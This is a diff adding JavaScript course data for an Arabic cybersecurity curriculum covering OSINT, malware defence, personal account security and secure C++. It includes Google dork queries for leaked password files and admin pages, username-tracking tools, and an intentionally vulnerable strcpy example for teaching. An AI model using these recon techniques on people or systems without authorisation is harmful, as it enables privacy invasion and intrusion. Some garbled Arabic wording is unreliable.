+<p>في أي اختبار اختراق (وفي أي هجوم حقيقي) الاستطلاع هو الخطوة الأولى؛ لأن <b>معظم سقوط النظام يبدأ بمعلومة مكشوفة</b>: كلمة مرور في ملف PDF قديم، بريد موظف ظهر في مسح مهني، خادم قديم بلا إصلاح…</p>
+<h3>سلبي مقابل إيجابي</h3>
+<ul><li><b>Passive Recon:</b> لا تلمس الهدف مباشرة (WHOIS، سجلات DNS القديمة، Wayback، بحث). أقل رؤية في الشبكة الهدف وأكثر أمانًا.</li>
+<li><b>Active Recon:</b> تلمس الهدف (ping، مسح منافذ، قراءة الترويسات). أدق، ويظهر أثرًا.</li>
+<li><b>OSINT على الأشخاص</b> أكثر حساسية بخصوصية؛ الاستخدام الدفاعي (فحص بصمتك، تدريب فريقك على الوعي) مقبول، وخلاف ذلك خطر قانوني وأخلاقي.</li></ul>
+<div class="note danger">قاعدة صارمة: استخدم ما هنا في <b>المعرفة، الخصوصية، الدفاع</b> Only. لا تستهدف أشخاصًا أو مؤسسات بلا إذن؛ OSINT أداة، والاستعمال مسؤوليتك.</div>`},
+{id:'o2', title:'مصادر المعلومات وأدواتها', lvl:'i', html:`<h3>الويب ككل</h3>
+<ul><li><b>Google Dorks:</b> معاملات بحث متقدمة تصطاد ملفات متسربة وصفحات إدارة مثل: <code>intitle:"index of"</code> و <code>filetype:pdf "password"</code> و <code>site:example.com inurl:admin</code>.</li>
+<li><b>WHOIS:</b> من يملك الدومين ومتى انتهى؟ <code>who.is</code> أو الأمر <code>whois</code>.</li>
+<li><b>DNS:</b> سجلات A و MX و TXT وSRV؛ <code>dig ANY example.com</code>.</li>
+<li><b>crt.sh:</b> سجل الشهادات يكشف subdomains (النطاقات الفرعية) التي تصدرت شهادات.</li>
+<li><b>Wayback Machine:</b> النسخ القديمة للموقع والصفحات المحذوفة.</li>
+<li><b>Shodan و Censys:</b> محركات تبحث الأجهزة المتصلة بالإنترنت والمنافذ المكشوفة.</li>
+<li><b>HIBP (Have I Been Pwned):</b> هل بريدك ظهر في اختراق معروف؟ أداة دفاعية ممتازة.</li>
+<li><b>Sherlock و WhatsMyName:</b> تتبع اسم مستخدم واحد عبر مئات المواقع.</li>
+<li><b>EXIF:</b> الصور قد تحمل إحداثيات GPS ونوع الكاميرا؛ أزلها قبل النشر.</li></ul>
+<h3>أهم مهارة القلب</h3>
+<p>OSINT الاحترافي = <b>حفظ الملاحظات وتصنيفها وربطها</b>. ادجّر دومين، بريد، IP، اسم مستخدم، صور، تواريخ… ثم اسأل: ماذا تكشف هذه المعلومات عن بعضها؟</p>
+<div class="note blue">الجودة ليست من كثرة الأدوات بل من التحليل؛ من يجمع ويقرأ بعين متكاملة يفهم، والباقي تلعب.</div>`},
+{id:'o3', title:'أخلاقيات OSINT والدفاع الذاتي', lvl:'i', html:`<p>OSINT سلاح ذو حدّين. كم <b>مدافع</b>، ابدأ من نفسك: ما الذي يمكن للعالم كشفه عنك؟</p>
+<h3>جرد ذاتي (Self-audit)</h3>
+<ol><li>ابحث عن اسمك على Google وبصياغات متنوعة؛ ما ظهر؟</li>
+<li>HIBP لبريدك وحساباتك؛ إن ظهر تسرّب فغيّر كلمات المرور فورًا.</li>
+<li>افحص الصور (exiftool) ثم أزل المعلومات المضافة قبل النشر.</li>
+<li>أغلق الحسابات القديمة والمنشورات غير المناسبة.</li>
+<li>فعّل 2FA على كل حساب مهم، ولا تعتمد على SMS وحده.</li></ol>
+<h3>مبادئ ذهبية</h3>
+<ul><li>استخدم <b>معلومات عامة فقط</b>؛ لا تدخل في الحسابات حتى لو «الخافية».</li>
+<li>لا تنشر معلومات شخصية عن أشخاص دون إذن.</li>
+<li>اختراق البريد أو الحسابات (حتى بإذن القليل) له عواقب قانونية.</li></ul>
+<div class="note ok">مقولة مفيدة: «ما بيني أن يعرفه العالم؟» — اجعل الفجوة بين ما تعرفه وما ينشره صفرًا؛ هكذا يقلل خطر التعرض.</div>`}
+],
+quiz:[
+{q:'الفرق بين الاستطلاع السلبي (Passive) والإيجابي (Active)؟', o:['السلبي لا يلامس الهدف مباشرة، والإيجابي يتفاعل معه','السلبي أسرع دائمًا','لا فرق'], a:0, e:'Passive يجمع المعلومات من مصادر عامة دون ملامسة الهدف، Active يتصل به مباشرة ويترك أثرًا.'},
+{q:'أداة crt.sh تفيد في:', o:['إيجاد الحسابات الاجتماعية','إيجاد الشهادات TLS المسجلة للدومين ومن ثم Subdomains','تشغيل برنامج'], a:1, e:'سجل Certificate Transparency العام يكشف النطاقات الفرعية التي حصلت على شهادة.'},
+{q:'الاستخدام الصحيح لـ HIBP (Have I Been Pwned):', o:['اختراق بريد الآخرين','التحقق هل بريدك ظهر في اختراق معروف لمعالجة فورية','شراء كلمات مرور'], a:1, e:'HIBP أداة دفاعية مجانية: ابحث ببريدك، فإن ظهر في تسرب فغيّر كلمة المرور وفعّل 2FA.'}
+]});
+
+
+UNITS.push({
+id:'malware', icon:'🦠', title:'البرمجيات الخبيثة والدفاع', desc:'الفيروسات والفدية، مدخلها، وكيف تحمي نفسك وعائلتك',
+lessons:[
+{id:'m1', title:'سلالات البرمجيات الخبيثة', lvl:'m', html:`<table><tr><th>النوع</th><th>ماذا يفعل</th><th>مثال شهير</th></tr>
+<tr><td>Virus</td><td>يرسّخ نفسه في ملفات وينتشر عند التشغيل</td><td>أشكال كثيرة قديمة</td></tr>
+<tr><td>Worm</td><td>ينتشر ذاتيًا عبر الشبكة</td><td>WannaCry (SMB)</td></tr>
+<tr><td>Trojan</td><td>يقدّم نفسه كبرنامج مفيد</td><td>Emotet</td></tr>
+<tr><td>Ransomware</td><td>يشفّر ملفاتك ويطلب فدية</td><td>LockBit و WannaCry</td></tr>
+<tr><td>Spyware / Keylogger</td><td>يراقب ويصدّر كل ضغطة مفتاح</td><td>تجسّس المراقبين والمنافقات</td></tr>
+<tr><td>Rootkit</td><td>يرسّخ بعمق ويمنع كشفه</td><td>«المُختبِئ» في النظام</td></tr>
+<tr><td>Botnet</td><td>يجنّد الأجهزة لهجمات DDoS والتعدين</td><td>Mirai (IoT)</td></tr></table>
+<h3>كيف تدخل؟</h3>
+<ul><li>التصيّد بمرفقات (Office macros، ملفات ZIP مزيّفة).</li>
+<li>تنزيل «كراك» ومواقع المحتوى القرصد.</li>
+<li>ثغرات المتصفح والملحقات القديمة.</li>
+<li>الشبكة المشتركة والفضائح المفتوحة.</li></ul>
+<div class="note">معظم الإصابات يرجع إلى <b>نقرة المستخدم</b>: فتح مرفق، تنزيل كراك، نقر رابط التصيّد. وعادات التحقق أقوى من أي حل تقني.</div>`},
+{id:'m2', title:'دفاعك الشخصي: 6 قواعد حاسمة', lvl:'m', html:`<ol><li><b>التحديث التلقائي لكل شيء:</b> نحو 80% من الاختراقات العادية تغلقها التحديثات (نظام، متصفح، برامج).</li>
+<li><b>مضاد فرد جيد فقط:</b> Windows Defender كافٍ للمستخدم العادي، مع عقل مطمئن «كل باج فاير» — إرفاق.</li>
+<li><b>لا تفتح مرفقًا لا تتوقعه:</b> حتى من صديق؛ الحسابات تُسحب وتُرمش.</li>
+<li><b>تنزيلات رسمية فقط:</b> من موقع المصنّع، وليس من «مواقع التحميل السريع».</li>
+<li><b>لا تضع USB من مصدر مجهول:</b> أبدًا؛ USB ناقل الهجوم المفضل.</li>
+<li><b>نسخ احتياطي 3-2-1:</b> 3 نسخ، على وسائط مختلفة، واحدة خارج الموقع (offline/cloud). وهو أنجع دفاع من فدية.</li></ol>
+<h3>إذا شكت أن جهازك مصاب</h3>
+<ul><li>افصل الشبكة فورًا (أطفئ Wi-Fi أو اسحب الكابل)، لكن لا تُطفئ الجهاز في الحال؛ الذاكرة قد تساعد في التحقيق.</li>
+<li>الوضع الآمن (Safe Mode) ثم فحص شامل وإزالة ما بدأ مع التشغيل (Autoruns).</li>
+<li>لو فدية: <b>لا تدفع</b>؛ الدعم لا يضمن استرجاعك، ويموّل الشبكة الإجرامية.</li></ul>
+<div class="note ok">الحقيقة المجرّبة: الجميع ستُهاجم يومًا ما. الفرق بين خسارة صغيرة وكارثة هو <b>التحديث + النسخ الاحتياطي</b> قبل الحادثة.</div>`}
+],
+quiz:[
+{q:'الفرق بين Virus و Worm:', o:['لا فرق','Worm ينتشر ذاتيًا عبر الشبكة، بينما Virus يحتاج إجراء المستخدم لفتح ملف','Virus أسرع دائمًا'], a:1, e:'Worm ينتشر ذاتيًا عبر الشبكة، بينما Virus يلزم تفاعل المستخدم مع ملف مصاب.'},
+{q:'أقوى دفاع شخصي ضد الفدية (Ransomware):', o:['مضاد درسات فقط','نسخ احتياطي 3-2-1 مع نسخة منفصلة عن الشبكة','إيقاف التحديثات'], a:1, e:'النسخ الاحتياطي المنفصل يعني استرجاعًا كاملًا دون دفع ودون الضياع.'},
+{q:'إذا اكتشفت فدية على جهازك، الأفضل:', o:['الدفع فورًا','فصل الشبكة، عدم الدفع، وإبلاغ الجهات المختصة','إعادة التشغيل 100 مرة'], a:1, e:'الدفع لا يضمن شيء؛ افصل الشبكة، أبلغ، واستعن بالنسخ الاحتياطية والجهات الرسمية.'}
+]});
+
+
+UNITS.push({
+id:'personal', icon:'👤', title:'الأمن الشخصي والخصوصية', desc:'كلمات المرور، MFA، التصيّد، والبصمة الرقمية',
+lessons:[
+{id:'p1', title:'كلمات المرور وكيف تنكسر', lvl:'m', html:`<p>كلمة قوية = <b>الطول أولًا</b> ثم التنوّع. «P@ssw0rd» ضعيفة رغم الرموز لأنها قاموسية. الأسلم الآن:</p>
+<ul><li><b>جملة مرور (Passphrase):</b> «قطار-أزرق-صبار-مغناطيس-77» أسهل للحفظ وأقوى من كلمة «معقدة» قصيرة.</li>
+<li><b>مدير كلمات مرور (Bitwarden / 1Password / KeePassXC):</b> كلمة رئيسية قوية واحدة، والباقي عشوائي فريد لكل موقع.</li>
+<li><b>لا تكرّر كلمة المرور:</b> موقع واحد يُخترق وتُسرّب كلمات ممرورك إن كررت. هجوم <b>Credential Stuffing</b> يجنّب كل حساب تفعّلت فيه نفس الكلمة.</li>
+<li><b>مثال مقارنة:</b> 8 أحرف عشوائية تُكسَر بجهاز قوي بسرعة؛ جملة من 15 حرفًا صعبًا جدًا مع العمل المتأخر.</li></ul>
+<div class="note blue">حسّن ميزانية الأمن: مدير كلمات مرور + جملة رئيسية قوية؛ بحلول يوم قد تكتشف نقطة الانطلاق.</div>`},
+{id:'p2', title:'التصيّد: كيف تكشفه في 10 ثوان', lvl:'m', html:`<p><b>التصيّد (Phishing)</b> رسائل وصفحات مزيفة تسرق حسابك أو بطاقتك. أهم علامات:</p>
+<ul><li><b>الإلحاح:</b> «حسابك سيُغلق خلال 24 ساعة!!»؛ المهاجم يحرّكك للسرعة لا التفكير.</li>
+<li><b>دومين مزيّف:</b> <code>paypa1.com</code> (رقم 1 بدل l)، <code>microsoft-support.xyz</code>؛ اقرأ الدومين كاملًا وبدقّة.</li>
+<li><b>روابط مخفية:</b> مرّر الماوس على الرابط قبل النقر؛ إن الدومين غريب، لا تنقر.</li>
+<li><b>طلب بيانات البريدة:</b> أي جهة رسمية لا تطلب كلمة مرور أو رمز OTP عبر واتساب أو رسالة عادية أبدًا.</li></ul>
+<h3>قواعد الأمان</h3>
+<ol><li>لا تدخل من روابط الرسائل؛ افتح الموقع الرسمي يدويًا.</li>
+<li>تحقق من الدومين الحقيقي (مثل microsoft.com لا microsoft-support.xyz).</li>
+<li>عند الشك، راجع صاحب الحساب بعناية عبر قناة رسمية.</li>
+<li>فعّل 2FA؛ فهو يحبس الخطر حتى لو بدا التصيّد مقنعًا بعض الوقت.</li></ol>
+<div class="note">تدرّب: أعد رؤية رسائل التصيّد في صندوق (السبام) التي وصلت لك فعلًا وحدّد علاماتها؛ هذه أقرب تدريبة واقعية.</div>`},
+{id:'p3', title:'التحقق من خطوتين (MFA) والبصمة الرقمية', lvl:'m', html:`<h3>MFA / 2FA</h3>
+<ul><li><b>SMS:</b> خيار مقبول لكن قابل للاختطاف عبر SIM Swap؛ ليس الأفضل.</li>
+<li><b>تطبيق TOTP (Aegis، Google Authenticator، Authy):</b> أفضل بكثير ومحصّن ضد البرمجيات المرسلة.</li>
+<li><b>مفاتيح FIDO2 / Passkeys (YubiKey أو Passkey في هاتفك):</b> أقوى إجابة؛ مقاوم للتصيّد لأنه مُربوط بالدومين الحقيقي.</li></ul>
+<h3>البصمة الرقمية</h3>
+<p>كل ما منشور عنك علنًا. دروس OSINT تنطق هنا من الجهة الدفاعية:</p>
+<ul><li>حسابات قديمة؟ <b>أغلق واحذف</b>.</li>
+<li>لا تنشر موقعك ولا تواريخ سفرك ولا صور للعائلة تُظهر تفاصيل حساسة (رقم منزل، مدرسة، شارة).</li>
+<li>التصفح الخاص لا يخفيك من مزوّدي الخدمة؛ و VPN يخفي IP لكنه لا يصنعك مجهولًا تمامًا.</li>
+<li>Messenger و Instagram يجنم من الـ Data Brokers؛ راجع إعدادات الخصوصية، ونفّذ «الحق في الحذف».</li></ul>
+<div class="note ok">خطة لمسة سريعة: [2FA على كل حساب مهم] + [مدير كلمات مرور] + [HIBP للبريد] — ثلاث خطوات تُقصّر مرحلة كثيرة.</div>`}
+],
+quiz:[
+{q:'أقوى نوع من التحقق من خطوتين:', o:['SMS','FIDO2 / Passkeys','أسئلة سرية'], a:1, e:'مفاتيح FIDO2 و passkeys مقاومة للتصيّد ومُربوطة بالدومين الحقيقي.'},
+{q:'كيف تتحقق أن رابط رسالة ليس مزيفًا؟', o:['ابحث عن الرسالة','مرّر ماوس الرابط واعرض الهدف الحقيقي وادقق الدومين','انقر بسرعة'], a:1, e:'الدومين الحقيقي يظهر عند التمرير؛ تحقق أنه الرسمي وليس شبيهًا له.'},
+{q:'أفضل نظام لكلمات المرور:', o:['كلمة قوية واحدة متكررة','كلمة عشوائية فريدة لكل موقع مخزّنة في مدير كلمات مرور','ملف نصي مكشوف'], a:1, e:'مدير كلمات مرور يعطي فريداً لكل موقع، ومع جملة رئيسية قوية أقوى حلّ عملي.'}
+]});
+
+
+/* وحدة C++ للأمن السيبراني — برمجة أنظمة وأدوات آمنة */
+UNITS.push({
+  id:'cpp', icon:'⚙️', title:'C++ للأمن السيبراني', desc:'من أول برنامج إلى أدوات فحص حقيقية: الذاكرة، المؤشرات، STL، والكتابة الآمنة',
+  lessons:[
+    {id:'cpp1', title:'لماذا C++ في الأمن السيبراني؟', lvl:'m', html:`<p><b>C++</b> هي لغة الأداء العالي التي بُنيت بها معظم الأدوات الأمنية الحقيقية: محركات التحليل، أدوات الهندسة العكسية، أنظمة كشف التسلل، وحتى أجزاء من أنظمة التشغيل والمتصفحات. تعلّمها يفتح لك ما لا تصله اللغات المُدارة.</p>
+<h3>أين تجد C++ فعليًا؟</h3>
+<ul><li><b>الأدوات:</b> Nmap و Wireshark و Metasploit (أجزاؤه الحرجة) و YARA — كلها C/C++.</li>
+<li><b>الأنظمة:</b> Linux kernel و Windows internals مكتوبة بلغة قريبة من العتاد.</li>
+<li><b>التحليل:</b> قراءة الملفات التنفيذية (PE/ELF) وتحليل الذاكرة يتطلبان تحكمًا دقيقًا بالبايتات.</li>
+<li><b>الدفاع:</b> أنظمة الحماية وبرامج مكافحة الفيروسات تحتاج أداءً لا يتحمّل توقفًا.</li></ul>
+<h3>ما الذي يميزها؟</h3>
+<table><tr><th>الميزة</th><th>الفائدة الأمنية</th></tr>
+<tr><td>تحكم مباشر بالذاكرة</td><td>فهم الثغرات من الداخل: Buffer Overflow وUse-After-Free.</td></tr>
+<tr><td>أداء عالٍ جدًا</td><td>فحص ملايين السجلات والحزم دون تأخير.</td></tr>
+<tr><td>وصول لنظام التشغيل</td><td>syscalls، sockets خام، وقراءة ملفات على مستوى البايت.</td></tr>
+<tr><td>كود يُترجم إلى آلة</td><td>لا VM ولا تفسير؛ يصعب التلاعب بالمنطق وقت التشغيل.</td></tr></table>
+<h3>الثمن الذي تدفعه</h3>
+<p>مع القوة تأتي المسؤولية: <b>أنت</b> من يدير الذاكرة، وأي خطأ قد يتحول إلى ثغرة قابلة للاستغلال. لذلك ستتعلم في هذه الوحدة C++ الحديثة (C++17/20) وأسلوب <b>RAII</b> الذي يقلّل الأخطاء إلى الحد الأدنى.</p>
+<div class="note ok">الهدف ليس أن تصبح خبيرًا في اللغة في أسبوع، بل أن تقرأ كودًا أمنيًا وتكتب أدوات صغيرة موثوقة — وهذا وحده يضعك أمام كثيرين.</div>`},
+
+    {id:'cpp2', title:'بيئة العمل: المترجم وCMake وأول أداة', lvl:'m', html:`<p>قبل أي كود، جهّز بيئة نظيفة. على Linux:</p>
+<pre><code>sudo apt install build-essential gdb cmake
+g++ --version   # يجب أن يظهر g++ 11 أو أحدث</code></pre>
+<p>على Windows استخدم <b>MSYS2</b> أو Visual Studio Build Tools. على macOS: <code>xcode-select --install</code> ثم <code>brew install cmake</code>.</p>
+<h3>أول برنامج: بصمة ملف</h3>
+<pre><code>#include &lt;iostream&gt;
+#include &lt;fstream&gt;
+#include &lt;vector&gt;
+
+int main(int argc, char** argv) {
+    if (argc != 2) {
+        std::cerr &lt;&lt; "usage: fileinfo &lt;path&gt;\\n";
+        return 1;
+    }
+    std::ifstream in(argv[1], std::ios::binary);
+    if (!in) {
+        std::cerr &lt;&lt; "cannot open file\\n";
+        return 1;
+    }
+    std::vector&lt;char&gt; buf((std::istreambuf_iterator&lt;char&gt;(in)),
+                            std::istreambuf_iterator&lt;char&gt;());
+    std::cout &lt;&lt; "size: " &lt;&lt; buf.size() &lt;&lt; " bytes\\n";
+    return 0;
+}</code></pre>
+<h3>رايات الترجمة التي يجب أن تستخدمها دائمًا</h3>
+<pre><code>g++ -std=c++20 -Wall -Wextra -Wpedantic -Wconversion -O2 main.cpp -o fileinfo</code></pre>
+<ul><li><code>-Wall -Wextra</code>: يكشف معظم الأخطاء المنطقية قبل التشغيل.</li>
+<li><code>-Wconversion</code>: يحذّرك من تحويلات الأنواع التي تفقد بيانات.</li>
+<li><code>-O2</code>: تحسين الأداء (لا تستخدمه أثناء التصحيح مع gdb).</li>
+<li><code>-g</code>: يضيف معلومات التصحيح — استخدمه في نسخة التطوير.</li></ul>
+<h3>CMake في دقيقة</h3>
+<pre><code>cmake_minimum_required(VERSION 3.20)
+project(fileinfo CXX)
+set(CMAKE_CXX_STANDARD 20)
+add_executable(fileinfo main.cpp)
+target_compile_options(fileinfo PRIVATE -Wall -Wextra -Wpedantic)</code></pre>
+<div class="note blue">اتبع قاعدة: <b>إصدار التطوير</b> مع <code>-g -fsanitize=address,undefined</code>، و<b>إصدار الإنتاج</b> مع <code>-O2 -DNDEBUG</code>. لا تخلط بينهما.</div>`},
+
+    {id:'cpp3', title:'الأنواع والتحويلات: أين تولد الثغرات؟', lvl:'m', html:`<p>معظم الثغرات في C++ ليست «سحرًا»، بل أخطاء أنواع وحسابات. ابدأ بفهم الحجم والدلالة.</p>
+<h3>أحجام شائعة (64-bit)</h3>
+<table><tr><th>النوع</th><th>الحجم</th><th>ملاحظة</th></tr>
+<tr><td><code>char</code></td><td>1 بايت</td><td>قد يكون signed أو unsigned حسب المنصة.</td></tr>
+<tr><td><code>int</code></td><td>4 بايت</td><td>مدى ±2.1 مليار تقريبًا.</td></tr>
+<tr><td><code>long long</code></td><td>8 بايت</td><td>استخدمه لأحجام الملفات.</td></tr>
+<tr><td><code>size_t</code></td><td>8 بايت</td><td>غير سالب؛ النوع الصحيح للفهارس والأحجام.</td></tr></table>
+<h3>الفيض (Overflow) — مثال خطر</h3>
+<pre><code>#include &lt;cstdint&gt;
+#include &lt;limits&gt;
+
+bool safe_add(std::int64_t a, std::int64_t b, std::int64_t&amp; out) {
+    if ((b &gt; 0 &amp;&amp; a &gt; std::numeric_limits&lt;std::int64_t&gt;::max() - b) ||
+        (b &lt; 0 &amp;&amp; a &lt; std::numeric_limits&lt;std::int64_t&gt;::min() - b)) {
+        return false;  // تجاوز محتمل
+    }
+    out = a + b;
+    return true;
+}</code></pre>
+<p>في كود التحقق من الحدود، استخدم دائمًا <b>طرح</b> بدل جمع: <code>if (pos &gt; size - len)</code> وليس <code>if (pos + len &gt; size)</code>، لأن الأخير قد يفيض ويصبح صغيرًا فيمرّ.</p>
+<h3>التحويلات الضمنية</h3>
+<pre><code>int n = -1;
+std::size_t i = n;        // i = 18446744073709551615 !!
+if (i &gt; 10) { /* دائمًا صحيح */ }</code></pre>
+<p>الحل: <code>static_cast</code> مع فحص القيمة، أو <code>std::cmp_less</code> من <code>&lt;utility&gt;</code> للمقارنة الآمنة بين signed وunsigned.</p>
+<div class="note warn">قاعدة ذهبية: <b>لا تثق في أي رقم يأتي من المستخدم أو الشبكة</b>. كل طول، حجم، أو فهرس يجب أن يُفحص قبل الاستخدام.</div>`},
+
+    {id:'cpp4', title:'المؤشرات والذاكرة: stack و heap', lvl:'i', html:`<p>المؤشر عنوان. فهمه شرط لفهم الثغرات. عند تشغيل برنامج، تُقسَّم الذاكرة إلى مناطق:</p>
+<ul><li><b>Stack:</b> سريع، تلقائي، صغير (عادة 1–8 MB)، يخزّن المتغيرات المحلية وعناوين العودة.</li>
+<li><b>Heap:</b> كبير، يدوي، أبطأ، يخزّن ما تطلبه من <code>new</code> أو <code>malloc</code>.</li>
+<li><b>Data/BSS:</b> المتغيرات العامة والثوابت.</li>
+<li><b>Text:</b> الكود التنفيذي (للقراءة فقط).</li></ul>
+<h3>أساسيات المؤشر</h3>
+<pre><code>int x = 42;
+int* p = &amp;x;        // p يحمل عنوان x
+std::cout &lt;&lt; *p;    // 42 — إزالة الإشارة
+*p = 7;             // تغيير x عبر المؤشر
+
+int* q = nullptr;   // دائمًا ابدأ بـ nullptr
+if (q) { /* آمن */ }</code></pre>
+<h3>المراجع بدل المؤشرات</h3>
+<pre><code>void bump(int&amp; v) { v++; }   // مرجع: لا يمكن أن يكون فارغًا
+void maybe(int* v) { if (v) (*v)++; }</code></pre>
+<p>استخدم المراجع عندما يكون العنصر إلزاميًا، والمؤشر عندما يكون اختياريًا أو عند التعامل مع APIs قديمة.</p>
+<h3>لماذا تهمّنا؟</h3>
+<p>ثغرة <b>Use-After-Free</b> تحدث عندما تستخدم مؤشرًا بعد تحرير الذاكرة، و<b>Double Free</b> عند تحرير نفس العنوان مرتين. كلتاهما من أخطر أنواع الثغرات لأن المهاجم قد يتحكم بالذاكرة المحررة ويضع فيها بياناته.</p>
+<div class="note danger">لا تُعد أبدًا مؤشرًا إلى متغير محلي (stack) من دالة — ستحصل على عنوان غير صالح فورًا بعد عودة الدالة.</div>`},
+
+    {id:'cpp5', title:'إدارة الذاكرة الحديثة: RAII وSmart Pointers', lvl:'i', html:`<p>القاعدة الذهبية في C++ الحديثة: <b>لا تملك ذاكرة خامًا يدويًا</b>. استخدم RAII — أي أن المورد يُحرَّر تلقائيًا عند خروج الكائن من النطاق.</p>
+<h3>الطريقة القديمة (خطر)</h3>
+<pre><code>void bad() {
+    char* buf = new char[1024];
+    if (some_check_fails()) return;   // تسريب!
+    delete[] buf;
+}</code></pre>
+<h3>الطريقة الحديثة</h3>
+<pre><code>#include &lt;memory&gt;
+#include &lt;vector&gt;
+
+void good() {
+    auto buf = std::make_unique&lt;char[]&gt;(1024);  // يُحرَّر تلقائيًا
+    std::vector&lt;unsigned char&gt; data(4096);      // أنظف وأأمن
+}</code></pre>
+<h3>متى تستخدم أي شيء؟</h3>
+<table><tr><th>الأداة</th><th>الاستخدام</th></tr>
+<tr><td><code>std::vector</code></td><td>الافتراضي لكل مصفوفة ديناميكية.</td></tr>
+<tr><td><code>std::string</code></td><td>الافتراضي لكل نص.</td></tr>
+<tr><td><code>std::unique_ptr</code></td><td>ملكية واحدة واضحة.</td></tr>
+<tr><td><code>std::shared_ptr</code></td><td>ملكية مشتركة (استخدمه بحذر — يضيف تكلفة).</td></tr></table>
+<h3>أداة عملية: محرر موارد آمن</h3>
+<pre><code>class File {
+    std::FILE* f_ = nullptr;
+public:
+    explicit File(const char* path) : f_(std::fopen(path, "rb")) {
+        if (!f_) throw std::runtime_error("open failed");
+    }
+    ~File() { if (f_) std::fclose(f_); }   // لا تسريب
+    File(const File&amp;) = delete;            // منع النسخ المزدوج
+    File&amp; operator=(const File&amp;) = delete;
+    std::FILE* get() const { return f_; }
+};</code></pre>
+<div class="note ok">لو طبّقت RAII في كل مشروع، ستمنع بصمت أكثر من نصف أخطاء الذاكرة الشائعة. هذا ليس تجميلًا — هذا فرق بين أداة تُستخدم وأداة تُسبب حادثًا.</div>`},
+
+    {id:'cpp6', title:'السلاسل والمصفوفات: Buffer Overflow', lvl:'i', html:`<p>ثغرة <b>Buffer Overflow</b> هي أشهر ثغرة في تاريخ C/C++: كتابة بيانات أكبر من المساحة المخصصة، فتُغطى بيانات مجاورة — وأحيانًا عنوان العودة في الـ stack.</p>
+<h3>مثال كلاسيكي</h3>
+<pre><code>#include &lt;cstring&gt;
+
+void vulnerable(const char* input) {
+    char buf[64];
+    std::strcpy(buf, input);   // لا يعرف حجم buf!
+}</code></pre>
+<p>إذا كان <code>input</code> أطول من 63 حرفًا، ستفيض الكتابة خارج <code>buf</code>. في الأنظمة القديمة قد يؤدي ذلك لتنفيذ كود.</p>
+<h3>الكتابة الصحيحة</h3>
+<pre><code>void safe(const std::string&amp; input) {
+    std::string buf = input.substr(0, 63);  // C++ — لا حدود يدوية
+    // ...
+}
+
+// عند التعامل مع C APIs:
+char out[64];
+std::snprintf(out, sizeof(out), "%s", input);  // يضمن إنهاء NULL</code></pre>
+<h3>قواعد عملية</h3>
+<ul><li>استخدم <code>std::string</code> و<code>std::string_view</code> بدل <code>char*</code>.</li>
+<li>لا تستخدم <code>strcpy</code> أو <code>sprintf</code> أو <code>gets</code> أبدًا.</li>
+<li>عند قراءة من الشبكة: حدّد الحجم الأقصى وتحقق منه قبل النسخ.</li>
+<li>افحص دائمًا <code>len &lt;= sizeof(buf) - 1</code> قبل أي نسخ يدوي.</li></ul>
+<h3>لماذا لا يزال هذا مهمًا للدفاع؟</h3>
+<p>قراءة تقارير الثغرات (CVE) تفترض أنك تفهم الفرق بين <b>stack overflow</b> و<b>heap overflow</b> و<b>out-of-bounds read</b>. هذه الوحدة تعطيك المفردات التي تستخدمها فرق الاستجابة.</p>
+<div class="note warn">للتجربة العملية: شغّل الكود المصاب داخل جهاز افتراضي معزول فقط، ومع <code>-fsanitize=address</code> لترى الخطأ بدل أن ينهار البرنامج بصمت.</div>`},
+
+    {id:'cpp7', title:'Structs وClasses وconst الصحيحة', lvl:'i', html:`<p>لتنظيم أدواتك، تحتاج أنواعًا واضحة. في الأمن، الوضوح يعني قابلية التدقيق.</p>
+<h3>struct لبيانات بسيطة</h3>
+<pre><code>struct Finding {
+    std::string host;
+    std::uint16_t port = 0;
+    std::string service;
+    bool risky = false;
+};
+
+void print(const Finding&amp; f) {   // const reference: بلا نسخ وبلا تعديل
+    std::cout &lt;&lt; f.host &lt;&lt; ':' &lt;&lt; f.port &lt;&lt; " -> " &lt;&lt; f.service &lt;&lt; '\\n';
+}</code></pre>
+<h3>class مع ثوابت</h3>
+<pre><code>class Scanner {
+public:
+    explicit Scanner(std::string host, std::uint16_t max_port = 1024)
+        : host_(std::move(host)), max_port_(max_port) {}
+
+    void run() const {              // الدالة لا تعدّل الحالة
+        for (std::uint16_t p = 1; p &lt;= max_port_; ++p) {
+            check(p);
+        }
+    }
+private:
+    void check(std::uint16_t port) const;
+    std::string host_;
+    std::uint16_t max_port_;
+};</code></pre>
+<h3>قواعد تجعل كودك قابلًا للمراجعة</h3>
+<ul><li><code>const</code> على كل ما لا يتغير — يمنع أخطاء ويوثّق النية.</li>
+<li><code>explicit</code> على الباني أحادي الوسيط لمنع تحويلات ضمنية مفاجئة.</li>
+<li><code>std::move</code> عند نقل ملكية نص أو حاوية كبيرة.</li>
+<li>أعضاء private دائمًا، وواجهة عامة صغيرة.</li></ul>
+<div class="note blue">عند مراجعة كود أمني، ابدأ بالسؤال: «من يملك هذه البيانات؟ ومن يستطيع تعديلها؟» — التصميم الجيد يجيب عن السؤالين بوضوح.</div>`},
+
+    {id:'cpp8', title:'STL: الحاويات والخوارزميات في الأدوات', lvl:'i', html:`<p>معظم وقتك في كتابة الأدوات سيذهب للبيانات: قراءة، تصفية، عدّ، وربط. STL تختصر عليك آلاف الأسطر.</p>
+<h3>الحاويات الأساسية</h3>
+<table><tr><th>الحاوية</th><th>الاستخدام الأمني</th></tr>
+<tr><td><code>std::vector</code></td><td>قائمة منافذ، سجلات، بايتات ملف.</td></tr>
+<tr><td><code>std::map</code> / <code>unordered_map</code></td><td>ربط IP بعدد المحاولات، خدمة بمنفذ.</td></tr>
+<tr><td><code>std::set</code></td><td>إزالة التكرار من النطاقات الفرعية.</td></tr>
+<tr><td><code>std::string_view</code></td><td>تمرير نص دون نسخ.</td></tr></table>
+<h3>مثال: تحليل سجل دخول</h3>
+<pre><code>#include &lt;fstream&gt;
+#include &lt;sstream&gt;
+#include &lt;map&gt;
+
+std::map&lt;std::string, int&gt; failed_logins(const std::string&amp; path) {
+    std::map&lt;std::string, int&gt; fails;
+    std::ifstream in(path);
+    std::string line;
+    while (std::getline(in, line)) {
+        if (line.find("Failed password") == std::string::npos) continue;
+        std::istringstream ss(line);
+        std::string word, ip;
+        while (ss &gt;&gt; word) {
+            if (word == "from") { ss &gt;&gt; ip; break; }
+        }
+        if (!ip.empty()) ++fails[ip];
+    }
+    return fails;
+}</code></pre>
+<h3>خوارزميات تفيدك</h3>
+<pre><code>#include &lt;algorithm&gt;
+std::sort(v.begin(), v.end());
+auto it = std::find(v.begin(), v.end(), 22);
+bool any = std::any_of(v.begin(), v.end(), [](int p){ return p &lt; 1024; });
+std::count_if(v.begin(), v.end(), [](int p){ return p == 443; });</code></pre>
